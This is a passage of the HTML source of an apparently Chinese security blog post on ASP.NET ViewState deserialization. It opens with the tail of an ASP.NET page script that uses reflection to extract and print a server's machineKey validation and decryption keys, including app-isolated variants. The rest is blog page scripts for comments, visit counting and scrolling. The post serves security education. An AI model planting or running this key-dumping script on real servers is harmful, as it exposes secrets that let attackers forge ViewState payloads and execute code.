typeMachineKeyMasterKeyProvider.GetMethod(&quot;GetValidationKey&quot;).Invoke(instance, new object[0]);</span><br><span class="line">    byte[] _validationKey = (byte[])validationKey.GetType().GetMethod(&quot;GetKeyMaterial&quot;).Invoke(validationKey, new object[0]);</span><br><span class="line">    var encryptionKey = typeMachineKeyMasterKeyProvider.GetMethod(&quot;GetEncryptionKey&quot;).Invoke(instance, new object[0]);</span><br><span class="line">    byte[] _decryptionKey = (byte[])validationKey.GetType().GetMethod(&quot;GetKeyMaterial&quot;).Invoke(encryptionKey, new object[0]);</span><br><span class="line">    //==========================================================================</span><br><span class="line">    Response.Write(&quot;&lt;br/&gt;&lt;b&gt;ASP.NET 4.0 and below:&lt;/b&gt;&lt;br/&gt;&quot;);</span><br><span class="line">    byte[] autogenKeys = (byte[])typeof(HttpRuntime).GetField(&quot;s_autogenKeys&quot;, System.Reflection.BindingFlags.NonPublic | System.Reflection.BindingFlags.Static).GetValue(null);</span><br><span class="line">    int validationKeySize = 64;</span><br><span class="line">    int decryptionKeySize = 24;</span><br><span class="line">    byte[] validationKeyAuto = new byte[validationKeySize];</span><br><span class="line">    byte[] decryptionKeyAuto = new byte[decryptionKeySize];</span><br><span class="line">    System.Buffer.BlockCopy(autogenKeys, 0, validationKeyAuto, 0, validationKeySize);</span><br><span class="line">    System.Buffer.BlockCopy(autogenKeys, validationKeySize, decryptionKeyAuto, 0, decryptionKeySize);</span><br><span class="line">    string appName = HttpRuntime.AppDomainAppVirtualPath;</span><br><span class="line">    string appId = HttpRuntime.AppDomainAppId;</span><br><span class="line">    Response.Write(&quot;&lt;br/&gt;&quot;);</span><br><span class="line">    Response.Write(&quot;&lt;b&gt;appName:&lt;/b&gt; &quot; + appName);</span><br><span class="line">    Response.Write(&quot;&lt;br/&gt;&quot;);</span><br><span class="line">    Response.Write(&quot;&lt;b&gt;appId:&lt;/b&gt; &quot; + appId);</span><br><span class="line">    Response.Write(&quot;&lt;br/&gt;&quot;);</span><br><span class="line">    Response.Write(&quot;&lt;b&gt;initial validationKey (not useful for direct use):&lt;/b&gt; &quot;);</span><br><span class="line">    Response.Write(BitConverter.ToString(validationKeyAuto).Replace(&quot;-&quot;, string.Empty));</span><br><span class="line">    Response.Write(&quot;&lt;br/&gt;&quot;);</span><br><span class="line">    Response.Write(&quot;&lt;b&gt;initial decryptionKey (not useful for direct use):&lt;/b&gt; &quot;);</span><br><span class="line">    Response.Write(BitConverter.ToString(decryptionKeyAuto).Replace(&quot;-&quot;, string.Empty));</span><br><span class="line">    Response.Write(&quot;&lt;br/&gt;&quot;);</span><br><span class="line">    byte[] _validationKeyAutoAppSpecific = validationKeyAuto.ToArray();</span><br><span class="line">    int dwCode3 = StringComparer.InvariantCultureIgnoreCase.GetHashCode(appName);</span><br><span class="line">    _validationKeyAutoAppSpecific[0] = (byte)(dwCode3 &amp; 0xff);</span><br><span class="line">    _validationKeyAutoAppSpecific[1] = (byte)((dwCode3 &amp; 0xff00) &gt;&gt; 8);</span><br><span class="line">    _validationKeyAutoAppSpecific[2] = (byte)((dwCode3 &amp; 0xff0000) &gt;&gt; 16);</span><br><span class="line">    _validationKeyAutoAppSpecific[3] = (byte)((dwCode3 &amp; 0xff000000) &gt;&gt; 24);</span><br><span class="line">    Response.Write(&quot;&lt;b&gt;App specific ValidationKey (when uses IsolateApps):&lt;/b&gt; &quot;);</span><br><span class="line">    Response.Write(BitConverter.ToString(_validationKeyAutoAppSpecific).Replace(&quot;-&quot;, string.Empty));</span><br><span class="line">    Response.Write(&quot;&lt;br/&gt;&quot;);</span><br><span class="line">    byte[] _validationKeyAutoAppIdSpecific = validationKeyAuto.ToArray();</span><br><span class="line">    int dwCode4 = StringComparer.InvariantCultureIgnoreCase.GetHashCode(appId);</span><br><span class="line">    _validationKeyAutoAppIdSpecific[4] = (byte)(dwCode4 &amp; 0xff);</span><br><span class="line">    _validationKeyAutoAppIdSpecific[5] = (byte)((dwCode4 &amp; 0xff00) &gt;&gt; 8);</span><br><span class="line">    _validationKeyAutoAppIdSpecific[6] = (byte)((dwCode4 &amp; 0xff0000) &gt;&gt; 16);</span><br><span class="line">    _validationKeyAutoAppIdSpecific[7] = (byte)((dwCode4 &amp; 0xff000000) &gt;&gt; 24);</span><br><span class="line">    Response.Write(&quot;&lt;b&gt;AppId Auto specific ValidationKey (when uses IsolateByAppId):&lt;/b&gt; &quot;);</span><br><span class="line">    Response.Write(BitConverter.ToString(_validationKeyAutoAppIdSpecific).Replace(&quot;-&quot;, string.Empty));</span><br><span class="line">    Response.Write(&quot;&lt;br/&gt;&quot;);</span><br><span class="line">    byte[] _decryptionKeyAutoAutoAppSpecific = decryptionKeyAuto.ToArray();</span><br><span class="line">    _decryptionKeyAutoAutoAppSpecific[0] = (byte)(dwCode3 &amp; 0xff);</span><br><span class="line">    _decryptionKeyAutoAutoAppSpecific[1] = (byte)((dwCode3 &amp; 0xff00) &gt;&gt; 8);</span><br><span class="line">    _decryptionKeyAutoAutoAppSpecific[2] = (byte)((dwCode3 &amp; 0xff0000) &gt;&gt; 16);</span><br><span class="line">    _decryptionKeyAutoAutoAppSpecific[3] = (byte)((dwCode3 &amp; 0xff000000) &gt;&gt; 24);</span><br><span class="line">    Response.Write(&quot;&lt;b&gt;App specific DecryptionKey (when uses IsolateApps):&lt;/b&gt; &quot;);</span><br><span class="line">    Response.Write(BitConverter.ToString(_decryptionKeyAutoAutoAppSpecific).Replace(&quot;-&quot;, string.Empty));</span><br><span class="line">    Response.Write(&quot;&lt;br/&gt;&quot;);</span><br><span class="line">    byte[] _decryptionKeyAutoAutoAppIdSpecific = decryptionKeyAuto.ToArray();</span><br><span class="line">    _decryptionKeyAutoAutoAppIdSpecific[4] = (byte)(dwCode4 &amp; 0xff);</span><br><span class="line">    _decryptionKeyAutoAutoAppIdSpecific[5] = (byte)((dwCode4 &amp; 0xff00) &gt;&gt; 8);</span><br><span class="line">    _decryptionKeyAutoAutoAppIdSpecific[6] = (byte)((dwCode4 &amp; 0xff0000) &gt;&gt; 16);</span><br><span class="line">    _decryptionKeyAutoAutoAppIdSpecific[7] = (byte)((dwCode4 &amp; 0xff000000)&gt;&gt; 24);</span><br><span class="line">    Response.Write(&quot;&lt;b&gt;AppId Auto specific DecryptionKey (when uses IsolateByAppId):&lt;/b&gt; &quot;);</span><br><span class="line">    Response.Write(BitConverter.ToString(_decryptionKeyAutoAutoAppIdSpecific).Replace(&quot;-&quot;, string.Empty));</span><br><span class="line">    Response.Write(&quot;&lt;br/&gt;&lt;hr/&gt;&quot;);</span><br><span class="line">    //==========================================================================</span><br><span class="line">    Response.Write(&quot;&lt;br/&gt;&lt;b&gt;ASP.NET 4.5 and above:&lt;/b&gt;&lt;br/&gt;&quot;);</span><br><span class="line">    Response.Write(&quot;&lt;br/&gt;&quot;);</span><br><span class="line">    Response.Write(&quot;&lt;b&gt;validationAlg:&lt;/b&gt; &quot; + config.Validation);</span><br><span class="line">    Response.Write(&quot;&lt;br/&gt;&quot;);</span><br><span class="line">    Response.Write(&quot;&lt;b&gt;validationKey:&lt;/b&gt;&quot; + BitConverter.ToString(_validationKey).Replace(&quot;-&quot;, string.Empty));</span><br><span class="line">    Response.Write(&quot;&lt;br/&gt;&quot;);</span><br><span class="line">    Response.Write(&quot;&lt;b&gt;decryptionAlg:&lt;/b&gt; &quot; + config.Decryption);</span><br><span class="line">    Response.Write(&quot;&lt;br/&gt;&quot;);</span><br><span class="line">    Response.Write(&quot;&lt;b&gt;decryptionKey:&lt;/b&gt;&quot; + BitConverter.ToString(_decryptionKey).Replace(&quot;-&quot;, string.Empty));</span><br><span class="line">    Response.Write(&quot;&lt;br/&gt;&lt;hr/&gt;&quot;);</span><br><span class="line">&#125;</span><br><span class="line"> </span><br><span class="line">public void Page_load()</span><br><span class="line">&#123;</span><br><span class="line">    Response.ContentEncoding = System.Text.Encoding.Default;</span><br><span class="line">    Response.Write(&quot;&lt;p style=&#x27;color:#ff0000;text-align:center;&#x27;&gt;GET .NET ViewState machineKey&lt;/p&gt;&quot;);</span><br><span class="line">   </span><br><span class="line">    GetAutoMachineKeys();</span><br><span class="line">&#125;</span><br><span class="line">&lt;/script&gt;</span><br></pre></td></tr></table></figure>
+
+
+    </div>
+  </div>
+  
+    <div class="copy-right">
+      <div class="markdown-body">
+        <blockquote>
+        
+        
+          本文作者 : 隐形卟 <br/>
+        
+        原文链接 : <a href="">http://example.com/2024/04/27/Viewstate%20%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96/</a><br>
+        版权声明 : 本博客所有文章除特别声明外，均采用 <a href="#">CC BY-NC-SA 4.0</a> 许可协议。转载请注明出处！
+        </blockquote>
+      </div>
+    </div>
+  
+  
+  
+    <div class="social-share"
+  style="margin-top: -2rem"
+  data-wechat-qrcode-title="<p>微信扫一扫</p>"
+  data-wechat-qrcode-helper="<p>微信右上角, 扫一扫分享</p>"
+   data-sites="qzone, qq, weibo, wechat, douban, google, facebook, twitter" 
+  
+>
+  <span style="color: #6b7487; font-size: 1.4rem;">分享到: </span>
+</div>
+<script src="https://cdn.bootcss.com/social-share.js/1.0.16/js/social-share.min.js" async>
+  
+
+  
+    <div id="reward">
+  
+    <p id="reward-meta">知识 & 情怀 | 二者兼得</p>
+  
+  <button id="reward-btn">
+    
+    <span>投食</span>
+  </button>
+  <div id="reward-qrcode">
+    
+      <div class="reward-qrcode--container">
+        <img class="qrcode-img" src="/images/wechat.png" alt="微信扫一扫, 向我投食">
+        <p class="qrcode-meta">微信扫一扫, 向我投食</p>
+      </div>
+    
+      <div class="reward-qrcode--container">
+        <img class="qrcode-img" src="/images/alipay.png" alt="支付宝扫一扫, 向我投食">
+        <p class="qrcode-meta">支付宝扫一扫, 向我投食</p>
+      </div>
+    
+  </div>
+
+</div>
+
+<script>
+  (() => {
+    let button = document.querySelector('#reward-btn'),
+      qrcode = document.querySelector('#reward-qrcode'),
+      display = false;
+    
+    button.addEventListener('click', () => {
+      qrcode.style.display = display ? 'none' : 'block'
+      display = !display
+    }, false)
+  })()
+</script>
+  
+
+  <div class="article-footer">
+    <div class="article-meta pull-left">
+      <span>
+        
+      </span>
+    </div>
+    <div class="article-meta pull-right">
+    </div>
+  </div>
+</div>
+
+
+  <aside id="sidebar">
+    <p id="sidebar-header"></p>
+    <ol id="sidebar-toc"></ol>
+  </aside>
+  <script async>setTimeout(generateToc, 10);</script>
+
+
+  <nav class="post-navigation">
+    
+      <div class="nav-pre">
+        <i class="iconfont icon-prev"></i>
+        上一篇:
+        <a href="/2022/10/14/mssql%E6%95%B0%E6%8D%AE%E5%BA%93%E6%89%8B%E5%B7%A5%E6%B3%A8%E5%85%A5/" target="_self">mssql数据库手工注入</a>
+      </div>
+    
+    
+  </nav>
+
+  
+    <a href="#comment" class="comment-anchor"></a>
+<div class="comment-title"><i class="iconfont icon-footprint"></i> 留下足迹 <i class="iconfont icon-footprint"></i></div>
+<div id="vcomments"></div>
+
+<script defer>
+  if( true ) {
+    let path = getRealPath()
+    new Valine({
+      el: "#vcomments",
+      appId: "",
+      appKey: "",
+      notify: false,
+      verify: false,
+      avatar: "robohash",
+      placeholder: "正确填写邮箱, 才能及时收到回复哦♪(^∇^*)",
+      path
+    });
+  }
+</script>
+   
+
+  
+    <script defer>
+const valineAPI = (() => {
+  try {
+    AV.init("", "");
+  } catch(error) {}
+  const isExist = (identity) => {
+    identity = identity || getRealPath();
+    let query = new AV.Query('Timer');
+    return new Promise((resolve, reject) => {
+      query.equalTo("identity", identity);
+      query.find().then(results => {
+        resolve(results.length > 0);
+      }, error => reject(error));
+    })
+  }
+
+  const _get = (identity) => {
+    let query = null;
+    if(identity && identity instanceof Array){
+      let querys = [];
+      for(let i = 0; i < identity.length; ++i) {
+        querys[i] = new AV.Query('Timer');
+        querys[i].equalTo('identity', identity[i]);
+      }
+      query = AV.Query.or.apply(null ,querys);
+    } else {
+      identity = identity || getRealPath();
+      query = new AV.Query("Timer");
+      query.equalTo("identity", identity);
+    }
+
+    return new Promise((resolve, reject) => {
+      query.find()
+      .then(results => resolve(results))
+      .catch(error => reject(error))
+    })
+  }
+
+  const create = (identity) => {
+    identity = identity || getRealPath();
+    return new Promise((resolve, reject) => {
+      let Todo = AV.Object.extend('Timer');
+      let todo = new Todo();
+      todo.set("times", 1);
+      todo.set("identity", identity);
+      todo.save().then(res => resolve(true), error => reject(error));
+    })
+  }
+
+  const update = (identity) => {
+    identity = identity || getRealPath();
+    return new Promise((resolve, reject) => {
+      let query = new AV.Query('Timer');
+      query.equalTo("identity", identity);
+      query.find().then(todos => {
+        todos.forEach(todo => {
+          todo.set("times", todo.attributes.times + 1);
+        });
+        return AV.Object.saveAll(todos);
+      }).then(todos => resolve(true), error => reject(error));
+    })
+  }
+
+  return {
+    isExist,
+    _get,
+    update,
+    create
+  }
+})()
+
+const calcAndWriteTimes = () => {
+  let isPost = true;
+
+  let timerAllDOM = document.querySelectorAll(".article-timer");
+
+  if(isPost) {
+    let identity = timerAllDOM[0].getAttribute("data-identity");
+    valineAPI.isExist(identity)
+    .then(exist => {
+      if(exist) {
+        return valineAPI.update(identity);
+      }
+      return new Promise(resolve => resolve(true));
+    })
+    .then( succuess => valineAPI._get(identity))
+    .then( result => timerAllDOM[0].innerText = result[0].attributes.times)
+    .catch(error => console.log(error.message))
+    return ;
+  }
+
+  let timerDOMCache = {};
+
+  for(let timerDOM of timerAllDOM) {
+    let identity = timerDOM.getAttribute("data-identity");
+    if(timerDOMCache.hasOwnProperty(identity)){
+      timerDOMCache[identity].dom.push(timerDOM);
+    }else{
+      timerDOMCache[identity] = {
+        dom: [timerDOM],
+        times: undefined
+      };
+    }
+  }
+
+  let identities = Object.keys(timerDOMCache);
+  valineAPI._get(identities).then(results => {
+    for(let result of results) {
+      let {identity, times} = result.attributes;
+      timerDOMCache[identity].times = times;
+      timerDOMCache[identity].dom.map(item => item.innerText = times);
+    }
+    for(let identity of identities) {
+      if(timerDOMCache[identity].times){
+        continue;
+      }
+      timerDOMCache[identity].dom.map(item => item.innerText = 1);
+      valineAPI.create(identity);
+    }
+  }).catch(error => console.log(error.message))
+}
+
+if(true){
+  calcAndWriteTimes();
+}
+</script>
+   
+
+</div>
+
+
+      <footer>
+  <p class="site-info">
+    博客已萌萌哒运行<span id="time-to-now"></span><span class="my-face">(●'◡'●)ﾉ♥</span>
+    <br>
+    
+    <br>
+    
+  </p>
+</footer>
+
+
+
+<script>
+const timeToNowDOM = document.querySelector("#time-to-now");
+const startTimestamp = new Date(2020, 7, 10).getTime();
+
+const updateTimeStr = () => {
+  let offset = parseInt(
+      (new Date().getTime() - startTimestamp) / 1000,
+      10
+    ),
+    day = Math.floor(offset / 86400),
+    hour = Math.floor((offset % 86400) / 3600),
+    minute = Math.floor(((offset % 86400) % 3600) / 60),
+    second = Math.floor(((offset % 86400) % 3600) % 60);
+  timeToNowDOM.innerHTML =
+    day + "天" + hour + "小时" + minute + "分钟" + second + "秒";
+  setTimeout(updateTimeStr, 500);
+}
+
+setTimeout(updateTimeStr, 500);
+</script>
+
+
+      <div class="back-to-top hidden">
+  <span>
+    <i class="iconfont icon-60"></i><span></span>%
+  </span>
+</div>
+
+<script>
+const updateIconToTop = percent => {
+  let dom = document.querySelector(".back-to-top span span");
+  dom.innerText = percent;
+  if(percent < 1) {
+    document.querySelector(".back-to-top").className = "back-to-top hidden";
+  } else {
+    document.querySelector(".back-to-top").className = "back-to-top";
+  }
+}
+
+const handleScoll = () => {
+  let isRunning = false;
+  return () => {
+    if (isRunning) return;
+    isRunning = true;
+    window.requestAnimationFrame(timestamp => {
+      let scrollTop =
+          document.documentElement.scrollTop || document.body.scrollTop,
+        scrollHeight =
+          document.documentElement.scrollHeight ||
+          document.body.scrollHeight,
+        clientHeight =
+          document.documentElement.clientHeight ||
+          document.body.clientHeight;
+      isRunning = false;
+      if (scrollTop <= 1) {
+        updateIconToTop(0);
+        return;
+      }
+      if (scrollTop + clientHeight >= scrollHeight) {
+        updateIconToTop(100);
+      } else {
+        updateIconToTop(parseInt(
+          100 * scrollTop / (scrollHeight - clientHeight),
+          10
+        ));
+      }
+    });
+  };
+}
+
+const backToTop = () => {
+  let scrollTop =
+      document.documentElement.scrollTop || document.body.scrollTop,
+    delay = 10,
+    time = 200;
+  if (scrollTop <= 20) {
+    document.documentElement.scrollTop = 0;
+    document.body.scrollTop = 0;
+    return;
+  }
+  let step = Math.ceil(scrollTop * delay / time);
+  let timer = setInterval(() => {
+    scrollTop =
+      document.documentElement.scrollTop || document.body.scrollTop;
+    if (scrollTop - step <= 0) {
+      document.documentElement.scrollTop = 0;
+      document.body.scrollTop = 0;
+      clearInterval(timer);
+    } else {
+      document.documentElement.scrollTop = scrollTop - step;
+      document.body.scrollTop = scrollTop - step;
+    }
+  }, delay);
+}
+
+document.addEventListener("scroll", handleScoll(), false);
+
+document.querySelector(".back-to-top").addEventListener("click", backToTop, false);
+
+</script>
+
+    </div>
+
+    
+      <script type="text/javascript" src="//cdnjs.cloudflare.com/ajax/libs/mathjax/2.7.5/MathJax.js?config=TeX-MML-AM_CHTML" async></script>
+<script>
+  (() => {
+    const mathjaxConfig = {
+      showProcessingMessages: false, //关闭js加载过程信息
+      messageStyle: "none", //不显示信息
+      jax: ["input/TeX", "output/HTML-CSS"],
+      tex2jax: {
+        inlineMath: [["$", "$"], ["\\(", "\\)"]], //行内公式选择符
+        displayMath: [["$$", "$$"], ["\\[", "\\]"]], //段内公式选择符
+        skipTags: ["script", "noscript", "style", "textarea", "pre", "code", "a"] //避开某些标签
+      },
+      "HTML-CSS": {
+        availableFonts: ["STIX", "TeX"], //可选字体
+        showMathMenu: false //关闭右击菜单显示
+      }
+    }
+
+    let mathjaxInterval = setInterval(() => {
+      if(!window.MathJax){
+        return;
+      }
+      window.MathJax.Hub.Config(mathjaxConfig)
+      window.MathJax.Hub.Queue(["Typeset", MathJax.Hub, document.getElementById('app')])
+
+      clearInterval(mathjaxInterval)
+    }, 10)    
+  })()
+</script>
+    
+
+    <script src="https://cdn.bootcss.com/fancybox/3.5.2/jquery.fancybox.min.js" async></script>
+<script async>
+  let fancyTimer = setInterval(function(){
+    if(!window.$){
+      return;
+    }
+    $(document).ready(function() {
+      $(".post img").each(function () {
+        if($(this).parent().get(0).tagName.toLowerCase() === "a") {
+          return;
+        }
+        // $(this).attr("data-fancybox", "gallery"); // if you add 'data-fancybox', img will display after showed
+        var element = document.createElement("a");
+        $(element).attr("data-fancybox", "gallery");
+        $(element).attr("href", $(this).attr("src"));
+        $(this).wrap(element);
+      });
+      
+      clearInterval(fancyTimer);
+    });
+  }, 10);
+</script>
+
+    
+  </body>
+
+</html>
